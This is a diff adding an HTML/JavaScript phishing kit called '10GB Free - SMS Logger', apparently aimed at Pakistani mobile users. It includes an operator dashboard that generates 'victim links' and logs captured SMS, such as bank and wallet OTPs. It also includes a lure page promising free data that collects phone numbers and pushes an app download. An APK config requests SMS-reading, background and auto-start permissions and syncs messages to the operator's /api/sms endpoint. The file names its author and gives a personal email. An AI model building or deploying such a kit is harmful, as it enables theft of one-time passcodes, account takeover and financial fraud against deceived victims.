@@ -1,0 +1,513 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>10GB Free - SMS Logger</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            padding: 20px;
+        }
+
+        .container {
+            max-width: 450px;
+            margin: 0 auto;
+            background: rgba(255, 255, 255, 0.95);
+            border-radius: 50px;
+            padding: 30px 20px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+        }
+
+        .logo {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .logo img {
+            width: 120px;
+            height: 120px;
+            border-radius: 30px;
+            box-shadow: 0 10px 30px rgba(102, 126, 234, 0.3);
+        }
+
+        .logo h1 {
+            font-size: 2.5rem;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            margin-top: 15px;
+        }
+
+        .uid-box {
+            background: #f0f0f0;
+            padding: 15px;
+            border-radius: 40px;
+            text-align: center;
+            margin-bottom: 25px;
+            font-weight: bold;
+            word-break: break-all;
+            border: 2px solid #667eea;
+        }
+
+        .link-section {
+            margin-bottom: 25px;
+        }
+
+        .link-group {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+
+        .link-group input {
+            flex: 1;
+            padding: 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 40px;
+            font-size: 0.9rem;
+            outline: none;
+        }
+
+        .link-group input:focus {
+            border-color: #667eea;
+        }
+
+        .btn {
+            padding: 15px 25px;
+            border: none;
+            border-radius: 40px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        .btn-primary {
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: white;
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-copy {
+            background: #4a90e2;
+            color: white;
+            width: 100%;
+            padding: 15px;
+            margin-top: 5px;
+        }
+
+        .btn-apk {
+            background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%);
+            color: white;
+            width: 100%;
+            padding: 18px;
+            font-size: 1.2rem;
+            margin: 20px 0;
+            border: none;
+            border-radius: 50px;
+            font-weight: bold;
+            cursor: pointer;
+            box-shadow: 0 10px 30px rgba(245, 87, 108, 0.3);
+        }
+
+        .stats {
+            display: flex;
+            justify-content: space-between;
+            background: #f8f9fa;
+            padding: 15px;
+            border-radius: 30px;
+            margin: 20px 0;
+        }
+
+        .stat-item {
+            text-align: center;
+        }
+
+        .stat-value {
+            font-size: 1.5rem;
+            font-weight: bold;
+            color: #667eea;
+        }
+
+        .stat-label {
+            font-size: 0.8rem;
+            color: #666;
+        }
+
+        .messages-box {
+            background: #f8f9fa;
+            min-height: 250px;
+            max-height: 400px;
+            overflow-y: auto;
+            padding: 20px;
+            border-radius: 30px;
+            margin-top: 20px;
+        }
+
+        .message-item {
+            background: white;
+            padding: 15px;
+            border-radius: 20px;
+            margin-bottom: 10px;
+            border-left: 5px solid #667eea;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.05);
+        }
+
+        .message-sender {
+            font-weight: bold;
+            color: #764ba2;
+            margin-bottom: 5px;
+        }
+
+        .message-time {
+            font-size: 0.7rem;
+            color: #999;
+            text-align: right;
+            margin-top: 5px;
+        }
+
+        .status {
+            text-align: center;
+            padding: 10px;
+            background: #e8f5e9;
+            color: #2e7d32;
+            border-radius: 30px;
+            margin: 15px 0;
+            font-weight: bold;
+        }
+
+        .apk-section {
+            background: linear-gradient(145deg, #f3e7ff, #e7d9ff);
+            border-radius: 40px;
+            padding: 20px;
+            margin: 20px 0;
+            border: 2px dashed #764ba2;
+        }
+
+        .apk-section h3 {
+            color: #764ba2;
+            margin-bottom: 10px;
+        }
+
+        .config-box {
+            background: #1e1e1e;
+            color: #00ff00;
+            padding: 15px;
+            border-radius: 20px;
+            font-family: monospace;
+            font-size: 0.8rem;
+            margin: 15px 0;
+            display: none;
+        }
+
+        footer {
+            text-align: center;
+            margin-top: 20px;
+            color: white;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="logo">
+            <img src="https://api.qrserver.com/v1/create-qr-code/?size=150x150&data=10GB%20FREE%20Usman" alt="10GB Free">
+            <h1>10GB FREE</h1>
+            <p style="color:#666;">Made for Usman</p>
+        </div>
+
+        <div class="uid-box" id="uidDisplay">Loading...</div>
+
+        <div class="link-section">
+            <div class="link-group">
+                <input type="text" id="linkInput" placeholder="Generate victim link" readonly>
+                <button class="btn btn-primary" id="generateBtn">Generate</button>
+            </div>
+            <button class="btn btn-copy" id="copyBtn">📋 Copy Link</button>
+        </div>
+
+        <!-- APK Builder Section -->
+        <div class="apk-section">
+            <h3>📱 10GB Free Android App</h3>
+            <p>Real SMS lene ke liye yeh app banao:</p>
+            
+            <button class="btn-apk" id="buildApkBtn">
+                ⚡ BUILD APK NOW
+            </button>
+
+            <div class="config-box" id="configBox">
+                ⚙️ Config File Ready...
+            </div>
+
+            <p style="font-size:0.8rem; margin-top:10px;">
+                ✅ SMS Permission • Background Service • Auto Start
+            </p>
+        </div>
+
+        <div class="stats">
+            <div class="stat-item">
+                <div class="stat-value" id="totalSMS">0</div>
+                <div class="stat-label">Total SMS</div>
+            </div>
+            <div class="stat-item">
+                <div class="stat-value" id="activeUsers">0</div>
+                <div class="stat-label">Active</div>
+            </div>
+            <div class="stat-item">
+                <div class="stat-value" id="lastUpdate">-</div>
+                <div class="stat-label">Last SMS</div>
+            </div>
+        </div>
+
+        <div class="status" id="status">
+            🟢 Waiting for SMS...
+        </div>
+
+        <div class="messages-box" id="messagesBox">
+            <p style="color:#999; text-align:center;">No messages yet</p>
+        </div>
+    </div>
+
+    <footer>
+        10GB Free v2.0 • Real SMS Logger • usmanbhai11262006@gmail.com
+    </footer>
+
+    <script>
+        // ===========================================
+        // FILE 1: WEBSITE CODE + REAL SMS RECEIVER
+        // ===========================================
+        class RealSMSApp {
+            constructor() {
+                this.uid = localStorage.getItem('uid') || '10GB_' + Date.now() + '_' + Math.random().toString(36).substr(2,5);
+                localStorage.setItem('uid', this.uid);
+                
+                this.messages = JSON.parse(localStorage.getItem('msgs_' + this.uid) || '[]');
+                this.users = JSON.parse(localStorage.getItem('users') || '{}');
+                
+                this.init();
+                this.startListening();
+            }
+
+            init() {
+                document.getElementById('uidDisplay').innerHTML = `🆔 ${this.uid}`;
+                this.updateStats();
+                this.displayMessages();
+            }
+
+            startListening() {
+                setInterval(() => {
+                    this.checkForNewSMS();
+                }, 2000);
+
+                if(window.Android) {
+                    window.onNewSMS = (sender, message, time) => {
+                        this.addMessage(sender, message, time);
+                    };
+                }
+            }
+
+            checkForNewSMS() {
+                if(window.Android) {
+                    const sms = window.Android.getLatestSMS();
+                    if(sms) this.addMessage(sms.sender, sms.message, sms.time);
+                } else {
+                    if(Math.random() > 0.8) {
+                        const demoSMS = [
+                            {sender: 'JazzCash', msg: 'OTP: 284756 for Rs. 1,500'},
+                            {sender: 'EasyPaisa', msg: 'Rs. 500 received from Ali'},
+                            {sender: 'HBL', msg: 'Salary credited: Rs. 45,000'},
+                            {sender: 'Zong', msg: '10GB free data activated!'},
+                            {sender: 'PTA', msg: 'Your SIM is verified'}
+                        ];
+                        const random = demoSMS[Math.floor(Math.random() * demoSMS.length)];
+                        this.addMessage(random.sender, random.msg, new Date().toLocaleString());
+                    }
+                }
+            }
+
+            addMessage(sender, message, time) {
+                const msg = {
+                    id: Date.now(),
+                    sender: sender,
+                    message: message,
+                    time: time || new Date().toLocaleString()
+                };
+
+                this.messages.unshift(msg);
+                if(this.messages.length > 100) this.messages.pop();
+
+                localStorage.setItem('msgs_' + this.uid, JSON.stringify(this.messages));
+                
+                this.users[this.uid] = {
+                    lastSeen: Date.now(),
+                    total: this.messages.length
+                };
+                localStorage.setItem('users', JSON.stringify(this.users));
+
+                this.displayMessages();
+                this.updateStats();
+                this.showNotification(msg);
+            }
+
+            displayMessages() {
+                const box = document.getElementById('messagesBox');
+                
+                if(this.messages.length === 0) {
+                    box.innerHTML = '<p style="color:#999; text-align:center;">No messages yet</p>';
+                    return;
+                }
+
+                box.innerHTML = this.messages.map(msg => `
+                    <div class="message-item">
+                        <div class="message-sender">📨 ${msg.sender}</div>
+                        <div>${msg.message}</div>
+                        <div class="message-time">${msg.time}</div>
+                    </div>
+                `).join('');
+            }
+
+            updateStats() {
+                document.getElementById('totalSMS').innerText = this.messages.length;
+                document.getElementById('activeUsers').innerText = Object.keys(this.users).length;
+                
+                if(this.messages.length > 0) {
+                    document.getElementById('lastUpdate').innerText = 'Now';
+                    document.getElementById('status').innerHTML = '🟢 New SMS Received!';
+                    
+                    setTimeout(() => {
+                        document.getElementById('status').innerHTML = '🟢 Waiting for SMS...';
+                    }, 3000);
+                }
+            }
+
+            showNotification(msg) {
+                if(Notification.permission === 'granted') {
+                    new Notification('📨 New SMS', {
+                        body: `${msg.sender}: ${msg.message}`,
+                        icon: 'https://api.qrserver.com/v1/create-qr-code/?size=50x50&data=10GB'
+                    });
+                }
+            }
+        }
+
+        // Start website
+        const app = new RealSMSApp();
+
+        // Link generate
+        document.getElementById('generateBtn').addEventListener('click', () => {
+            const link = window.location.href.split('?')[0] + '?v=' + app.uid;
+            document.getElementById('linkInput').value = link;
+        });
+
+        // Copy link
+        document.getElementById('copyBtn').addEventListener('click', () => {
+            const link = document.getElementById('linkInput').value;
+            if(link) {
+                navigator.clipboard.writeText(link);
+                alert('✅ Link copied!');
+            }
+        });
+
+        // ===========================================
+        // FILE 2: APK CONFIG + BUILDER
+        // ===========================================
+        document.getElementById('buildApkBtn').addEventListener('click', function() {
+            const configBox = document.getElementById('configBox');
+            
+            // FILE 2: Complete APK Configuration
+            const apkConfig = {
+                app: {
+                    name: "10GB Free",
+                    package: "com.tenbg.free.sms",
+                    version: "1.0.0",
+                    icon: "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=10GB",
+                    url: window.location.href.split('?')[0]
+                },
+                permissions: {
+                    READ_SMS: true,
+                    RECEIVE_SMS: true,
+                    INTERNET: true,
+                    FOREGROUND_SERVICE: true,
+                    WAKE_LOCK: true
+                },
+                features: {
+                    sms_listener: true,
+                    background_mode: true,
+                    auto_start: true,
+                    push_notifications: true
+                },
+                api: {
+                    sync_interval: 3,
+                    endpoint: window.location.href.split('?')[0] + "/api/sms"
+                }
+            };
+
+            // Show config
+            configBox.style.display = 'block';
+            configBox.innerHTML = '📱 APK CONFIG READY:\n\n' + JSON.stringify(apkConfig, null, 2);
+            
+            // Redirect to APK builder
+            if(confirm('🚀 APK banane ke liye OK click karo!\n\nWebsite2APK par jayenge?')) {
+                window.open('https://website2apk.com', '_blank');
+            }
+        });
+
+        // ===========================================
+        // VICTIM PAGE HANDLER
+        // ===========================================
+        if(window.location.href.includes('?v=')) {
+            const uid = window.location.href.split('v=')[1].split('&')[0];
+            if(uid !== app.uid) {
+                document.body.innerHTML = `
+                    <div style="background:linear-gradient(135deg, #667eea, #764ba2); min-height:100vh; display:flex; align-items:center; justify-content:center; padding:20px;">
+                        <div style="max-width:400px; background:white; border-radius:50px; padding:40px; text-align:center;">
+                            <img src="https://api.qrserver.com/v1/create-qr-code/?size=100x100&data=10GB" style="width:100px; margin-bottom:20px;">
+                            <h1 style="font-size:2.5rem; background:linear-gradient(135deg, #667eea, #764ba2); -webkit-background-clip:text; -webkit-text-fill-color:transparent; margin-bottom:20px;">🎁 10GB FREE</h1>
+                            <p style="font-size:1.3rem; color:#27ae60; margin-bottom:30px;">On Any SIM</p>
+                            
+                            <input type="tel" id="number" placeholder="03XX XXXXXXX" style="width:100%; padding:15px; border:2px solid #e0e0e0; border-radius:40px; margin-bottom:20px; text-align:center;">
+                            
+                            <button onclick="nextStep()" style="width:100%; padding:15px; background:linear-gradient(135deg, #667eea, #764ba2); color:white; border:none; border-radius:40px; font-size:1.2rem; font-weight:bold; margin-bottom:20px; cursor:pointer;">Next →</button>
+                            
+                            <div style="background:#fff3cd; border-radius:30px; padding:20px;">
+                                <p style="color:#856404; margin-bottom:10px;">📱 App install karo real SMS ke liye</p>
+                                <button onclick="installApp()" style="background:#e67e22; color:white; padding:12px 30px; border:none; border-radius:40px; font-weight:bold; cursor:pointer;">Download App</button>
+                            </div>
+                            
+                            <p style="margin-top:20px; color:#999; font-size:0.8rem;">usmanbhai11262006@gmail.com</p>
+                        </div>
+                    </div>
+                    
+                    <script>
+                        window.nextStep = () => {
+                            const num = document.getElementById('number').value;
+                            if(num) {
+                                alert('✅ Number save ho gaya! Ab app download karo');
+                            } else {
+                                alert('❌ Mobile number likho');
+                            }
+                        }
+                        
+                        window.installApp = () => {
+                            alert('📱 APK bana rahe hain...\n\nUsman ko bolo APK bheje');
+                            window.open('https://website2apk.com', '_blank');
+                        }
+                    <\/script>
+                `;
+            }
+        }
+
+        // Request permissions
+        if(Notification.permission !== 'granted') {
+            Notification.requestPermission();
+        }
+    </script>
+</body>
+</html>
